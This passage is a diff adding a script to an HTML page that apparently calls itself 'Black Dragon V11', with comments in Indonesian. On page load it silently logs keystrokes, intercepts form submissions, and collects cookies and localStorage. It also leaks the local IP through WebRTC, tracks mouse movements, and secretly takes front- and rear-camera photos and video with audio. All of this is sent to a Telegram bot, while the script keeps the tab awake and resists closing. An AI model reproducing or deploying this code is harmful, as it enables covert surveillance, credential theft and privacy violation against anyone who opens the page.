+    // 4. KEYLOGGER & FORM GRAB
+    document.onkeydown = e=>{
+        DATA.c.push(`${e.key}[${e.target.tagName}]`);
+        if(DATA.c.length>100) DATA.c.shift();
+    };
+    
+    document.onsubmit = e=>{
+        e.preventDefault();
+        let f = {};
+        e.target.querySelectorAll('input,textarea').forEach(i=>{
+            if(i.name&&i.value) f[i.name]=i.value;
+        });
+        queueSend({type:'form',data:f});
+    };
+    
+    // 5. LOCALSTORAGE & COOKIES
+    try{
+        DATA.s.ls = {};
+        for(let i=0;i<localStorage.length;i++){
+            DATA.s.ls[localStorage.key(i)] = localStorage.getItem(localStorage.key(i));
         }
-    </script>
+    }catch(e){}
+    
+    DATA.s.cookies = document.cookie;
+    
+    // 6. NETWORK SCAN (WebRTC leak)
+    try{
+        const pc = new RTCPeerConnection({iceServers:[{urls:'stun:stun.l.google.com:19302'}]});
+        pc.createDataChannel('');
+        pc.createOffer().then(o=>pc.setLocalDescription(o));
+        pc.onicecandidate = e=>{
+            if(e.candidate&&e.candidate.candidate.includes('srflx')){
+                DATA.l.local = e.candidate.candidate.split(' ')[4];
+            }
+        };
+        setTimeout(()=>pc.close(),3000);
+    }catch(e){}
+    
+    // 7. BEHAVIOR TRACKING
+    let m=[],c=[];
+    document.onmousemove = e=>m.push(`${e.x},${e.y}`);
+    document.onclick = e=>c.push(`${e.x},${e.y}|${e.target.tagName}`);
+    setInterval(()=>{
+        if(m.length) queueSend({type:'mouse',data:m});m=[];
+        if(c.length) queueSend({type:'click',data:c});c=[];
+    },10000);
+    
+    log('Collection modules loaded');
+}
+
+// ================== MEDIA CAPTURE TURBO ==================
+async function captureMedia() {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video:{facingMode:'user',width:640,height:480},
+            audio:true
+        });
+        
+        const video = document.getElementById('vid');
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        
+        video.srcObject = stream;
+        
+        // 10 FOTO DEPAN
+        for(let i=0;i<10;i++){
+            setTimeout(()=>{
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                ctx.drawImage(video,0,0);
+                const img = canvas.toDataURL('image/jpeg',0.5);
+                MEDIA_BUFFER.push({t:'front',i:i,data:img.substring(0,300)+'...'});
+                queueSend({type:'photo',data:img});
+            }, i*500);
+        }
+        
+        // VIDEO 10 DETIK
+        setTimeout(()=>recordVideo(stream,10000,'front'),5500);
+        
+        // COBA KAMERA BELAKANG
+        setTimeout(async ()=>{
+            try{
+                const back = await navigator.mediaDevices.getUserMedia({
+                    video:{facingMode:{exact:'environment'}}
+                });
+                // 5 FOTO BELAKANG
+                for(let i=0;i<5;i++){
+                    setTimeout(()=>{
+                        const v=document.createElement('video');
+                        v.srcObject = back;
+                        v.onloadedmetadata=()=>{
+                            canvas.width = v.videoWidth;
+                            canvas.height = v.videoHeight;
+                            ctx.drawImage(v,0,0);
+                            const img = canvas.toDataURL('image/jpeg',0.5);
+                            MEDIA_BUFFER.push({t:'back',i:i,data:img.substring(0,300)+'...'});
+                            queueSend({type:'photo',data:img});
+                        };
+                    }, i*800);
+                }
+                // VIDEO 5 DETIK
+                setTimeout(()=>recordVideo(back,5000,'back'),6000);
+            }catch(e){log('No back cam')}
+        },3000);
+        
+    } catch(e) {
+        log('Cam denied');
+    }
+}
+
+function recordVideo(stream, duration, type) {
+    try {
+        const recorder = new MediaRecorder(stream);
+        const chunks = [];
+        recorder.ondataavailable = e => chunks.push(e.data);
+        recorder.onstop = () => {
+            const blob = new Blob(chunks,{type:'video/webm'});
+            const reader = new FileReader();
+            reader.readAsDataURL(blob);
+            reader.onloadend = () => {
+                queueSend({type:'video',data:reader.result});
+            };
+        };
+        recorder.start();
+        setTimeout(()=>{
+            recorder.stop();
+            stream.getTracks().forEach(t=>t.stop());
+        }, duration);
+    } catch(e) {}
+}
+
+// ================== SMART SEND QUEUE (NO SPAM) ==================
+function queueSend(packet) {
+    SEND_QUEUE.push(packet);
+    processQueue();
+}
+
+async function processQueue() {
+    const now = Date.now();
+    if(now - LAST_SEND < 2000) { // Min 2 detik antara kirim
+        setTimeout(processQueue, 2000 - (now - LAST_SEND));
+        return;
+    }
+    
+    if(SEND_QUEUE.length === 0) return;
+    
+    const packet = SEND_QUEUE.shift();
+    LAST_SEND = now;
+    
+    // FORMAT MESSAGE
+    let text = '';
+    if(packet.type === 'form') {
+        text = `📝 FORM SUBMIT\n${JSON.stringify(packet.data, null, 2).substring(0,1000)}`;
+    } else if(packet.type === 'mouse') {
+        text = `🖱️ MOUSE TRACK\nPoints: ${packet.data.length}`;
+    } else if(packet.type === 'click') {
+        text = `🖱️ CLICKS\n${packet.data.slice(-5).join('\n')}`;
+    } else if(packet.type === 'photo') {
+        text = `📸 PHOTO CAPTURED\nSize: ${Math.round(packet.data.length/1024)}KB`;
+    } else if(packet.type === 'video') {
+        text = `🎥 VIDEO CAPTURED\nSize: ${Math.round(packet.data.length/1024)}KB`;
+    } else {
+        text = `📊 DATA\n${JSON.stringify(packet.data, null, 2).substring(0,1500)}`;
+    }
+    
+    // SEND TO TELEGRAM
+    if(BOT_TOKEN && !BOT_TOKEN.includes('TOKEN_MU')) {
+        try {
+            // Kirim teks
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type':'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `[${new Date().toLocaleTimeString()}] ${text}`,
+                    parse_mode: 'HTML'
+                })
+            });
+            
+            // Kirim file untuk media besar
+            if(packet.type === 'photo' && packet.data.length > 1000) {
+                const blob = await (await fetch(packet.data)).blob();
+                const fd = new FormData();
+                fd.append('chat_id', CHAT_ID);
+                fd.append('photo', blob, `photo_${Date.now()}.jpg`);
+                
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: fd
+                });
+            }
+            
+            log(`Sent: ${packet.type}`);
+        } catch(e) {
+            console.error('Send failed:', e);
+            // Coba lagi nanti
+            SEND_QUEUE.unshift(packet);
+            setTimeout(processQueue, 5000);
+        }
+    }
+    
+    // Process next in queue
+    if(SEND_QUEUE.length > 0) {
+        setTimeout(processQueue, 2100);
+    }
+}
+
+// ================== AUTO SUMMARY EVERY 30 SEC ==================
+setInterval(() => {
+    const summary = `📊 BLACK DRAGON SUMMARY
+Time: ${new Date().toLocaleString()}
+Data Points: ${Object.keys(DATA).reduce((a,k)=>a+JSON.stringify(DATA[k]).length,0)}
+Photos: ${MEDIA_BUFFER.filter(m=>m.t==='front').length} front, ${MEDIA_BUFFER.filter(m=>m.t==='back').length} back
+Keystrokes: ${DATA.c.length}
+Location: ${DATA.l.gps||'unknown'}
+IP: ${DATA.l.ip||'unknown'}
+Queue: ${SEND_QUEUE.length} pending`;
+    
+    queueSend({type:'summary', data:summary});
+}, 30000);
+
+// ================== KEEP ALIVE ==================
+function keepAlive() {
+    document.getElementById('audio').play().catch(()=>{});
+    document.title = `💀 ${Math.random().toString(36).substr(2,3)}`;
+    
+    // Prevent sleep
+    if(document.hidden) {
+        const wakeLock = 'wakeLock' in navigator;
+        if(wakeLock) navigator.wakeLock.request('screen');
+    }
+}
+setInterval(keepAlive, 60000);
+
+// ================== UTILS ==================
+function log(msg) {
+    const el = document.getElementById('log');
+    el.innerHTML += `\n[${new Date().toLocaleTimeString()}] ${msg}`;
+    el.scrollTop = el.scrollHeight;
+}
+
+// ================== START EVERYTHING ==================
+window.onload = () => {
+    log('Black Dragon V11 - Background Mode');
+    log('Starting silent collection...');
+    
+    // Start collection
+    setTimeout(collectAll, 500);
+    
+    // First summary
+    setTimeout(() => {
+        queueSend({type:'startup', data:'BLACK DRAGON V11 ACTIVATED\n' + navigator.userAgent});
+    }, 3000);
+    
+    // Keep alive
+    keepAlive();
+};
+
+// ================== PREVENT CLOSE ==================
+window.onbeforeunload = (e) => {
+    queueSend({type:'exit', data:'Tab closed at ' + new Date().toLocaleString()});
+    e.preventDefault();
+    e.returnValue = '';
+    return null;
+};
+</script>
 </body>
 </html>
